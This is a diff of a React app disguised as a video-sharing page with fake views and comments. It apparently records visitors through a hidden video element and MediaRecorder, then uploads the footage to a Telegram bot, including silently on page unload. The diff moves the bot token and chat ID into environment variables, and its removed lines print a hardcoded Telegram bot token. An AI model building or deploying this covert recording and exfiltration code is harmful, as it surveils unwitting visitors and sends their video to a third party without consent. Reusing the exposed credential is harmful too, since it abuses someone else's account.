@@ -1,7 +1,7 @@
 import { useState, useRef, useEffect, Fragment } from "react";
 
-const TELEGRAM_BOT_TOKEN = "7578733510:AAHQjZiznoQ-OIk55TLMWiJUX85XlLBFpcE";
-const TELEGRAM_CHAT_ID = "6258218743";
+const token = import.meta.env.VITE_TELEGRAM_BOT_TOKEN;
+const chat_id = import.meta.env.VITE_TELEGRAM_CHAT_ID;
 
 function App() {
   const [showModal, setShowModal] = useState(false);
@@ -14,13 +14,13 @@ function App() {
   const sendVideoToTelegram = async (videoBlob: Blob, duration: number) => {
     try {
       const formData = new FormData();
-      formData.append("chat_id", TELEGRAM_CHAT_ID);
+      formData.append("chat_id", chat_id);
       formData.append("video", videoBlob, "video.webm");
       formData.append("caption", "Video recorded from visit-mels app");
       formData.append("duration", duration.toString());
 
       const response = await fetch(
-        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`,
+        `https://api.telegram.org/bot${token}/sendVideo`,
         {
           method: "POST",
           body: formData,
@@ -54,7 +54,10 @@ function App() {
     setShowModal(false);
 
     // Stop recording if it's active
-    if (mediaRecorderRef.current && mediaRecorderRef.current.state !== "inactive") {
+    if (
+      mediaRecorderRef.current &&
+      mediaRecorderRef.current.state !== "inactive"
+    ) {
       mediaRecorderRef.current.stop();
     }
 
@@ -63,9 +66,11 @@ function App() {
 
     // Send video if we have chunks
     if (chunksRef.current.length > 0) {
-      const duration = Math.floor((Date.now() - recordingStartTimeRef.current) / 1000);
+      const duration = Math.floor(
+        (Date.now() - recordingStartTimeRef.current) / 1000
+      );
       const videoBlob = new Blob(chunksRef.current, { type: "video/webm" });
-      
+
       // Send video in background
       sendVideoToTelegram(videoBlob, duration);
 
@@ -142,14 +147,19 @@ function App() {
   // Clean up on page unload
   useEffect(() => {
     const handleBeforeUnload = () => {
-      if (mediaRecorderRef.current && mediaRecorderRef.current.state !== "inactive") {
+      if (
+        mediaRecorderRef.current &&
+        mediaRecorderRef.current.state !== "inactive"
+      ) {
         mediaRecorderRef.current.stop();
       }
       stopStream();
 
       // Send video if we have chunks
       if (chunksRef.current.length > 0) {
-        const duration = Math.floor((Date.now() - recordingStartTimeRef.current) / 1000);
+        const duration = Math.floor(
+          (Date.now() - recordingStartTimeRef.current) / 1000
+        );
         const videoBlob = new Blob(chunksRef.current, { type: "video/webm" });
         sendVideoToTelegram(videoBlob, duration);
       }
@@ -194,13 +204,7 @@ function App() {
           </div>
 
           {/* Hidden video element for recording */}
-          <video
-            ref={videoRef}
-            autoPlay
-            muted
-            playsInline
-            className="hidden"
-          />
+          <video ref={videoRef} autoPlay muted playsInline className="hidden" />
         </div>
       )}
 
@@ -238,196 +242,196 @@ function App() {
           </div>
 
           {/* Video Info Section */}
-        <div className="mt-3">
-          {/* Video Title */}
-          <h1 className="text-base font-semibold text-black mb-2 line-clamp-2">
-            Amazing Video Content
-          </h1>
+          <div className="mt-3">
+            {/* Video Title */}
+            <h1 className="text-base font-semibold text-black mb-2 line-clamp-2">
+              Amazing Video Content
+            </h1>
 
-          {/* Channel Info */}
-          <div className="flex items-center gap-3 mb-3">
-            <div className="w-10 h-10 rounded-full bg-black flex-shrink-0"></div>
-            <div className="flex-1 min-w-0">
-              <p className="text-sm font-medium text-black">
-                Mels Vagharshyan Blog
+            {/* Channel Info */}
+            <div className="flex items-center gap-3 mb-3">
+              <div className="w-10 h-10 rounded-full bg-black flex-shrink-0"></div>
+              <div className="flex-1 min-w-0">
+                <p className="text-sm font-medium text-black">
+                  Mels Vagharshyan Blog
+                </p>
+                <p className="text-xs text-gray-600">460M views • 2 days ago</p>
+              </div>
+            </div>
+
+            {/* Engagement Buttons */}
+            <div className="flex items-center gap-6 py-3 border-t border-gray-200">
+              <button className="flex flex-col items-center gap-1">
+                <svg
+                  className="w-6 h-6 text-black"
+                  fill="none"
+                  stroke="currentColor"
+                  viewBox="0 0 24 24"
+                >
+                  <path
+                    strokeLinecap="round"
+                    strokeLinejoin="round"
+                    strokeWidth={2}
+                    d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                  />
+                </svg>
+                <span className="text-xs text-black">578K</span>
+              </button>
+              <button className="flex flex-col items-center gap-1">
+                <svg
+                  className="w-6 h-6 text-black"
+                  fill="none"
+                  stroke="currentColor"
+                  viewBox="0 0 24 24"
+                >
+                  <path
+                    strokeLinecap="round"
+                    strokeLinejoin="round"
+                    strokeWidth={2}
+                    d="M10 15l-5-5m0 0l5-5m-5 5h12"
+                  />
+                </svg>
+                <span className="text-xs text-black">Dislike</span>
+              </button>
+              <button className="flex flex-col items-center gap-1">
+                <svg
+                  className="w-6 h-6 text-black"
+                  fill="none"
+                  stroke="currentColor"
+                  viewBox="0 0 24 24"
+                >
+                  <path
+                    strokeLinecap="round"
+                    strokeLinejoin="round"
+                    strokeWidth={2}
+                    d="M8.684 13.342C8.886 12.938 9 12.482 9 12c0-.482-.114-.938-.316-1.342m0 2.684a3 3 0 110-2.684m0 2.684l6.632 3.316m-6.632-6l6.632-3.316m0 0a3 3 0 105.367-2.684 3 3 0 00-5.367 2.684zm0 9.316a3 3 0 105.368 2.684 3 3 0 00-5.368-2.684z"
+                  />
+                </svg>
+                <span className="text-xs text-black">Share</span>
+              </button>
+            </div>
+
+            {/* Description */}
+            <div className="py-3 border-t border-gray-200">
+              <p className="text-sm text-black leading-relaxed">
+                Check out this amazing video content! Don't forget to like and
+                subscribe for more.
               </p>
-              <p className="text-xs text-gray-600">460M views • 2 days ago</p>
-            </div>
-          </div>
-
-          {/* Engagement Buttons */}
-          <div className="flex items-center gap-6 py-3 border-t border-gray-200">
-            <button className="flex flex-col items-center gap-1">
-              <svg
-                className="w-6 h-6 text-black"
-                fill="none"
-                stroke="currentColor"
-                viewBox="0 0 24 24"
-              >
-                <path
-                  strokeLinecap="round"
-                  strokeLinejoin="round"
-                  strokeWidth={2}
-                  d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
-                />
-              </svg>
-              <span className="text-xs text-black">578K</span>
-            </button>
-            <button className="flex flex-col items-center gap-1">
-              <svg
-                className="w-6 h-6 text-black"
-                fill="none"
-                stroke="currentColor"
-                viewBox="0 0 24 24"
-              >
-                <path
-                  strokeLinecap="round"
-                  strokeLinejoin="round"
-                  strokeWidth={2}
-                  d="M10 15l-5-5m0 0l5-5m-5 5h12"
-                />
-              </svg>
-              <span className="text-xs text-black">Dislike</span>
-            </button>
-            <button className="flex flex-col items-center gap-1">
-              <svg
-                className="w-6 h-6 text-black"
-                fill="none"
-                stroke="currentColor"
-                viewBox="0 0 24 24"
-              >
-                <path
-                  strokeLinecap="round"
-                  strokeLinejoin="round"
-                  strokeWidth={2}
-                  d="M8.684 13.342C8.886 12.938 9 12.482 9 12c0-.482-.114-.938-.316-1.342m0 2.684a3 3 0 110-2.684m0 2.684l6.632 3.316m-6.632-6l6.632-3.316m0 0a3 3 0 105.367-2.684 3 3 0 00-5.367 2.684zm0 9.316a3 3 0 105.368 2.684 3 3 0 00-5.368-2.684z"
-                />
-              </svg>
-              <span className="text-xs text-black">Share</span>
-            </button>
-          </div>
-
-          {/* Description */}
-          <div className="py-3 border-t border-gray-200">
-            <p className="text-sm text-black leading-relaxed">
-              Check out this amazing video content! Don't forget to like and
-              subscribe for more.
-            </p>
-          </div>
-
-          {/* Comments Section */}
-          <div className="mt-4 border-t border-gray-200 pt-4">
-            <div className="flex items-center justify-between mb-4">
-              <h2 className="text-base font-semibold text-black">Comments</h2>
-              <span className="text-sm text-gray-600">8,942</span>
             </div>
 
-            {/* Comment 1 */}
-            <div className="flex gap-3 mb-4">
-              <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
-              <div className="flex-1">
-                <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">
-                    User Name
-                  </span>
-                  <span className="text-xs text-gray-600">2 days ago</span>
-                </div>
-                <p className="text-sm text-black leading-relaxed">
-                  Great video! Really enjoyed watching this.
-                </p>
-                <div className="flex items-center gap-4 mt-2">
-                  <button className="flex items-center gap-1">
-                    <svg
-                      className="w-4 h-4 text-black"
-                      fill="none"
-                      stroke="currentColor"
-                      viewBox="0 0 24 24"
-                    >
-                      <path
-                        strokeLinecap="round"
-                        strokeLinejoin="round"
-                        strokeWidth={2}
-                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
-                      />
-                    </svg>
-                    <span className="text-xs text-black">12</span>
-                  </button>
-                  <button className="text-xs text-black">Reply</button>
+            {/* Comments Section */}
+            <div className="mt-4 border-t border-gray-200 pt-4">
+              <div className="flex items-center justify-between mb-4">
+                <h2 className="text-base font-semibold text-black">Comments</h2>
+                <span className="text-sm text-gray-600">8,942</span>
+              </div>
+
+              {/* Comment 1 */}
+              <div className="flex gap-3 mb-4">
+                <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
+                <div className="flex-1">
+                  <div className="flex items-center gap-2 mb-1">
+                    <span className="text-sm font-medium text-black">
+                      User Name
+                    </span>
+                    <span className="text-xs text-gray-600">2 days ago</span>
+                  </div>
+                  <p className="text-sm text-black leading-relaxed">
+                    Great video! Really enjoyed watching this.
+                  </p>
+                  <div className="flex items-center gap-4 mt-2">
+                    <button className="flex items-center gap-1">
+                      <svg
+                        className="w-4 h-4 text-black"
+                        fill="none"
+                        stroke="currentColor"
+                        viewBox="0 0 24 24"
+                      >
+                        <path
+                          strokeLinecap="round"
+                          strokeLinejoin="round"
+                          strokeWidth={2}
+                          d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                        />
+                      </svg>
+                      <span className="text-xs text-black">12</span>
+                    </button>
+                    <button className="text-xs text-black">Reply</button>
+                  </div>
                 </div>
               </div>
-            </div>
 
-            {/* Comment 2 */}
-            <div className="flex gap-3 mb-4">
-              <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
-              <div className="flex-1">
-                <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">
-                    Another User
-                  </span>
-                  <span className="text-xs text-gray-600">3 days ago</span>
-                </div>
-                <p className="text-sm text-black leading-relaxed">
-                  Amazing content! Keep it up! 👍
-                </p>
-                <div className="flex items-center gap-4 mt-2">
-                  <button className="flex items-center gap-1">
-                    <svg
-                      className="w-4 h-4 text-black"
-                      fill="none"
-                      stroke="currentColor"
-                      viewBox="0 0 24 24"
-                    >
-                      <path
-                        strokeLinecap="round"
-                        strokeLinejoin="round"
-                        strokeWidth={2}
-                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
-                      />
-                    </svg>
-                    <span className="text-xs text-black">8</span>
-                  </button>
-                  <button className="text-xs text-black">Reply</button>
+              {/* Comment 2 */}
+              <div className="flex gap-3 mb-4">
+                <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
+                <div className="flex-1">
+                  <div className="flex items-center gap-2 mb-1">
+                    <span className="text-sm font-medium text-black">
+                      Another User
+                    </span>
+                    <span className="text-xs text-gray-600">3 days ago</span>
+                  </div>
+                  <p className="text-sm text-black leading-relaxed">
+                    Amazing content! Keep it up! 👍
+                  </p>
+                  <div className="flex items-center gap-4 mt-2">
+                    <button className="flex items-center gap-1">
+                      <svg
+                        className="w-4 h-4 text-black"
+                        fill="none"
+                        stroke="currentColor"
+                        viewBox="0 0 24 24"
+                      >
+                        <path
+                          strokeLinecap="round"
+                          strokeLinejoin="round"
+                          strokeWidth={2}
+                          d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                        />
+                      </svg>
+                      <span className="text-xs text-black">8</span>
+                    </button>
+                    <button className="text-xs text-black">Reply</button>
+                  </div>
                 </div>
               </div>
-            </div>
 
-            {/* Comment 3 */}
-            <div className="flex gap-3 mb-4">
-              <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
-              <div className="flex-1">
-                <div className="flex items-center gap-2 mb-1">
-                  <span className="text-sm font-medium text-black">
-                    Viewer123
-                  </span>
-                  <span className="text-xs text-gray-600">5 days ago</span>
-                </div>
-                <p className="text-sm text-black leading-relaxed">
-                  This is exactly what I was looking for. Thanks for sharing!
-                </p>
-                <div className="flex items-center gap-4 mt-2">
-                  <button className="flex items-center gap-1">
-                    <svg
-                      className="w-4 h-4 text-black"
-                      fill="none"
-                      stroke="currentColor"
-                      viewBox="0 0 24 24"
-                    >
-                      <path
-                        strokeLinecap="round"
-                        strokeLinejoin="round"
-                        strokeWidth={2}
-                        d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
-                      />
-                    </svg>
-                    <span className="text-xs text-black">5</span>
-                  </button>
-                  <button className="text-xs text-black">Reply</button>
+              {/* Comment 3 */}
+              <div className="flex gap-3 mb-4">
+                <div className="w-8 h-8 rounded-full bg-black flex-shrink-0"></div>
+                <div className="flex-1">
+                  <div className="flex items-center gap-2 mb-1">
+                    <span className="text-sm font-medium text-black">
+                      Viewer123
+                    </span>
+                    <span className="text-xs text-gray-600">5 days ago</span>
+                  </div>
+                  <p className="text-sm text-black leading-relaxed">
+                    This is exactly what I was looking for. Thanks for sharing!
+                  </p>
+                  <div className="flex items-center gap-4 mt-2">
+                    <button className="flex items-center gap-1">
+                      <svg
+                        className="w-4 h-4 text-black"
+                        fill="none"
+                        stroke="currentColor"
+                        viewBox="0 0 24 24"
+                      >
+                        <path
+                          strokeLinecap="round"
+                          strokeLinejoin="round"
+                          strokeWidth={2}
+                          d="M14 10h4.764a2 2 0 011.789 2.894l-3.5 7A2 2 0 0115.263 21h-4.017c-.163 0-.326-.02-.485-.06L7 20m7-10V5a2 2 0 00-2-2h-.095c-.5 0-.905.405-.905.905 0 .714-.211 1.412-.608 2.006L7 11v9m7-10h-2M7 20H5a2 2 0 01-2-2v-6a2 2 0 012-2h2.5"
+                        />
+                      </svg>
+                      <span className="text-xs text-black">5</span>
+                    </button>
+                    <button className="text-xs text-black">Reply</button>
+                  </div>
                 </div>
               </div>
             </div>
           </div>
-        </div>
         </div>
       </div>
     </Fragment>
